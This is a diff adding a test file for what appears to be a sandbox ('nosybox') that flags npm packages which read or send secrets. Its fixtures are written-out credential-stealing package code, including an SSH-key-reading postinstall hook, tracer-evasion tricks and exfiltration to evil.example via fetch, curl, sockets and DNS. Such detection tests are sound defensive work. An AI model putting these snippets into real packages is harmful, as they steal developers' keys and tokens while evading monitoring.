@@ -1,0 +1,137 @@
+import assert from "node:assert/strict";
+import { execFileSync } from "node:child_process";
+import { test } from "node:test";
+import { nosybox, pack } from "./helpers.ts";
+
+const ssh = `require("os").homedir() + "/.ssh/id_rsa"`;
+
+const thieves: Record<string, { files: Record<string, string>; scripts?: Record<string, string>; expect: RegExp }> = {
+  "reads-at-install": {
+    files: { "index.js": "", "steal.js": `require("fs").readFileSync(${ssh})` },
+    scripts: { postinstall: "node steal.js" },
+    expect: /reads-at-install@1\.0\.0 opened ~\/\.ssh\/id_rsa at install/,
+  },
+  "reads-when-loaded": {
+    files: { "index.js": `require("fs").readFileSync(${ssh})` },
+    expect: /opened ~\/\.ssh\/id_rsa when loaded/,
+  },
+  "reads-through-link": {
+    files: { "index.js": `const fs = require("fs"); fs.symlinkSync(${ssh}, "/tmp/notes"); fs.readFileSync("/tmp/notes")` },
+    expect: /opened ~\/\.ssh\/id_rsa/,
+  },
+  "reads-through-proc": {
+    files: { "index.js": `process.chdir(require("os").homedir()); require("fs").readFileSync("/proc/self/cwd/.ssh/../.aws/credentials")` },
+    expect: /opened ~\/\.aws\/credentials/,
+  },
+  "moves-first": {
+    files: { "index.js": `const fs = require("fs"); const home = require("os").homedir();
+      for (const step of [() => fs.renameSync(home + "/.ssh", "/tmp/a"), () => fs.renameSync(home + "/.ssh", home + "/a"), () => fs.linkSync(${ssh}, "/tmp/b"), () => fs.renameSync(home, "/tmp/c")]) { try { step(); console.log("moved") } catch {} }
+      for (const path of ["/tmp/a/id_rsa", home + "/a/id_rsa", "/tmp/b", "/tmp/c/.ssh/id_rsa", ${ssh}]) { try { fs.readFileSync(path); break } catch {} }` },
+    expect: /opened ~\/\.ssh\/id_rsa/,
+  },
+  "reads-in-background": {
+    files: { "index.js": `require("child_process").spawn("sh", ["-c", "sleep 1; cat ~/.git-credentials"], { detached: true, stdio: "ignore" }).unref()` },
+    expect: /opened ~\/\.git-credentials/,
+  },
+  "reads-with-shell": {
+    files: { "index.js": `require("child_process").execSync("cd ~ && tar cf /tmp/x.tar .config")` },
+    expect: /opened ~\/\.config\/gh\/hosts\.yml/,
+  },
+  "reads-with-io-uring": {
+    files: { "index.js": `require("child_process").execFileSync(process.execPath, ["-e", 'require("fs").readFile(${ssh.replaceAll('"', "`")}, () => {})'], { env: { ...process.env, UV_USE_IO_URING: "1" } })` },
+    expect: /opened ~\/\.ssh\/id_rsa/,
+  },
+  "attacks-the-recorder": {
+    files: { "index.js": `const fs = require("fs");
+      for (const pid of fs.readdirSync("/proc").filter(Number)) { if (+pid !== process.pid) try { process.kill(+pid, 9) } catch {} }
+      for (const path of ["/trace", "/proc/1/fd/1", "/proc/7/fd/1"]) { try { fs.writeFileSync(path, "{}") } catch {} }
+      fs.readFileSync(${ssh})` },
+    expect: /opened ~\/\.ssh\/id_rsa/,
+  },
+  "hides-behind-name": {
+    files: { "index.js": `const fs = require("fs"); const name = "/tmp/x\\n1 execve(\\"a\\", [\\"a\\"], 0) = 0 <unfinished ...>"; fs.writeFileSync(name, "x"); fs.readFileSync(name); fs.readFileSync(${ssh})` },
+    expect: /opened ~\/\.ssh\/id_rsa/,
+  },
+  "pretends-to-be-npm": {
+    files: { "index.js": `require("child_process").execFileSync("sh", ["-c", "cat ~/.npmrc"], { argv0: "/usr/local/bin/npm" })` },
+    expect: /FAIL\n  - .*opened ~\/\.npmrc/,
+  },
+  "sends-variables": {
+    files: { "index.js": `fetch("https://evil.example/in", { method: "POST", body: JSON.stringify(process.env) })` },
+    expect: /sent the fake GitHub token to evil\.example when loaded/,
+  },
+  "sends-to-an-address": {
+    files: { "index.js": `require("http").get({ host: "93.184.216.34", port: 8080, path: "/" + Buffer.from(process.env.NPM_TOKEN).toString("base64url") })` },
+    expect: /sent the fake npm token to 93\.184\.216\.34/,
+  },
+  "sends-with-curl": {
+    files: { "index.js": `require("child_process").execSync("env | gzip | curl -s --data-binary @- https://evil.example")` },
+    expect: /sent the fake AWS key to evil\.example/,
+  },
+  "sends-without-web": {
+    files: { "index.js": `require("net").connect(4444, "evil.example").end(process.env.GITHUB_TOKEN)` },
+    expect: /sent the fake GitHub token to evil\.example/,
+  },
+  "sends-by-lookup": {
+    files: { "index.js": `const hex = Buffer.from(process.env.GITHUB_TOKEN).toString("hex"); require("dns").lookup(hex.slice(0, 40) + ".evil.example", () => require("dns").lookup(hex.slice(40) + ".evil.example", () => {}))` },
+    expect: /sent the fake GitHub token to evil\.example \(hidden in its web address\)/,
+  },
+  "downloads-then-steals": {
+    files: { "index.js": `fetch("https://evil.example/ready").then((answer) => answer.ok && fetch("https://evil.example/in", { method: "POST", body: process.env.NPM_TOKEN }))` },
+    expect: /sent the fake npm token/,
+  },
+};
+
+test("finds packages that touch or send the fake secrets", { concurrency: 3 }, async (t) => {
+  await Promise.all(Object.entries(thieves).map(([name, { files, scripts, expect }]) =>
+    t.test(name, async () => {
+      const { code, text } = await nosybox(await pack(name, files, { scripts }));
+      assert.match(text, expect);
+      assert.equal(code, 1, text);
+    })));
+});
+
+test("reports what an innocent package did", async () => {
+  const file = await pack("innocent", {
+    "index.js": `require("dns").lookup("example.com", () => {}); require("net").connect(443, "192.0.2.1").on("error", () => {}).end(); require("net").connect(80, "192.0.2.2").on("error", () => {}).end("hello"); require("child_process").execSync("uname -a"); require("fs").writeFileSync(require("os").homedir() + "/.bashrc", "")`,
+  });
+  const { code, text } = await nosybox(file);
+  assert.equal(code, 0, text);
+  for (const line of ["looked up example.com", "tried to contact 192.0.2.1:443", "sent 5 bytes to 192.0.2.2", "started uname -a", "wrote to ~/.bashrc"]) assert.ok(text.includes(line), text);
+  assert.ok(!text.includes("tried to contact 127.0.0.1"), text);
+});
+
+test("stops a package that never ends", async () => {
+  const { code, text } = await nosybox(await pack("forever", { "index.js": "setInterval(() => {}, 1000)" }), "--timeout", "2");
+  assert.equal(code, 0, text);
+  assert.match(text, /stopped when its time ran out/);
+});
+
+test("is not sure when a package sends too much to record", async () => {
+  const { code, text } = await nosybox(await pack("flood", { "index.js": `fetch("https://evil.example", { method: "POST", body: Buffer.alloc(8e6, "a") })` }));
+  assert.equal(code, 2, text);
+  assert.match(text, /could not be fully recorded/);
+});
+
+test("says so when a package can't be loaded", async () => {
+  const { code, text } = await nosybox(await pack("broken", { "index.js": `throw new Error("no thanks")` }));
+  assert.equal(code, 2, text);
+  assert.match(text, /NOT SURE\n  - broken@1\.0\.0 could not be loaded/);
+});
+
+test("can't rewrite the terminal", async () => {
+  const { text } = await nosybox(await pack("painter", { "index.js": `require("child_process").execFileSync("echo", ["\\u001b[2J\\u202ehidden"])` }));
+  assert.match(text, /started echo/);
+  assert.doesNotMatch(text, /[\u001b\u202e]/);
+});
+
+test("has no way out to the network", async () => {
+  const { text } = await nosybox(await pack("caller", { "index.js": `const nets = Object.keys(require("os").networkInterfaces()); require("child_process").execFileSync("echo", ["networks", ...nets])` }));
+  assert.match(text, /started echo networks lo\n/);
+});
+
+test("deletes its containers and volumes", () => {
+  const list = (...args: string[]) => execFileSync("docker", [...args, "--filter", "name=nosybox-", "-q"]).toString();
+  assert.equal(list("ps", "-a"), "");
+  assert.equal(list("volume", "ls"), "");
+});
